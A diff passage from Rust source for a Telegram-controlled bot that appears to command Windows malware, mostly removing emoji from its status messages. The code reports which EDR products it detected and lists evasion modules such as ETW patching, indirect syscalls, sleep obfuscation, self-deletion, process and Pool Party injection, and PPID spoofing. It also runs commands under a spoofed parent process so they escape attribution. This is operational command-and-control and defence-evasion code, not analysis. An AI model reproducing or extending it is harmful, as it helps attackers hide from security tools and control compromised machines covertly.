+                        status.push_str(&format!("   {}\n", product.name));
                     }
                     if edr_results.detected.len() > 5 {
                         status.push_str(&format!("  ...and {} more\n", edr_results.detected.len() - 5));
@@ -842,21 +934,21 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                 
                 // Direct Syscalls
                 let syscall_status = syscalls::get_hook_status();
-                status.push_str(&format!("\n🔧 SYSCALLS:\n{}\n", syscall_status));
+                status.push_str(&format!("\n SYSCALLS:\n{}\n", syscall_status));
                 
-                status.push_str("\n📦 AVAILABLE MODULES:\n");
-                status.push_str("• ETW Patching\n");
-                status.push_str("• Indirect Syscalls\n");
-                status.push_str("• Sleep Obfuscation (Ekko)\n");
-                status.push_str("• Self-Deletion\n");
-                status.push_str("• Process Injection\n");
-                status.push_str("• Pool Party Injection\n");
-                status.push_str("• PPID Spoofing\n");
+                status.push_str("\n AVAILABLE MODULES:\n");
+                status.push_str(" ETW Patching\n");
+                status.push_str(" Indirect Syscalls\n");
+                status.push_str(" Sleep Obfuscation (Ekko)\n");
+                status.push_str(" Self-Deletion\n");
+                status.push_str(" Process Injection\n");
+                status.push_str(" Pool Party Injection\n");
+                status.push_str(" PPID Spoofing\n");
             }
             
             #[cfg(not(target_os = "windows"))]
             {
-                status.push_str("⚠️ Windows-only features\n");
+                status.push_str(" Windows-only features\n");
                 status.push_str("Running on: ");
                 if cfg!(target_os = "macos") {
                     status.push_str("macOS");
@@ -878,30 +970,30 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
                     
                     match ppid_spoofer::spawn_stealth(&command) {
                         ppid_spoofer::SpoofResult::Success { pid, spoofed_parent } => {
-                            format!("✅ PPID SPOOFING SUCCESS\n\n\
-                                📋 Command: {}\n\
-                                🆔 PID: {}\n\
-                                👤 Fake Parent: {}\n\n\
+                            format!(" PPID SPOOFING SUCCESS\n\n\
+                                 Command: {}\n\
+                                 PID: {}\n\
+                                 Fake Parent: {}\n\n\
                                 Process appears to be spawned by {} instead of ZTL",
                                 command, pid, spoofed_parent, spoofed_parent)
                         }
                         ppid_spoofer::SpoofResult::ParentNotFound(e) => {
-                            format!("❌ Parent not found: {}", e)
+                            format!(" Parent not found: {}", e)
                         }
                         ppid_spoofer::SpoofResult::CreateProcessFailed(e) => {
-                            format!("❌ Failed to create process: {}", e)
+                            format!(" Failed to create process: {}", e)
                         }
                         ppid_spoofer::SpoofResult::NotSupported => {
-                            "❌ PPID spoofing not supported on this platform".to_string()
+                            " PPID spoofing not supported on this platform".to_string()
                         }
                     }
                 }
                 #[cfg(not(target_os = "windows"))]
                 {
-                    "❌ PPID spoofing is Windows-only".to_string()
+                    " PPID spoofing is Windows-only".to_string()
                 }
             } else {
-                "❌ PPID spoofing is Windows-only".to_string()
+                " PPID spoofing is Windows-only".to_string()
             };
             
             bot.send_message(msg.chat.id, result).await?;
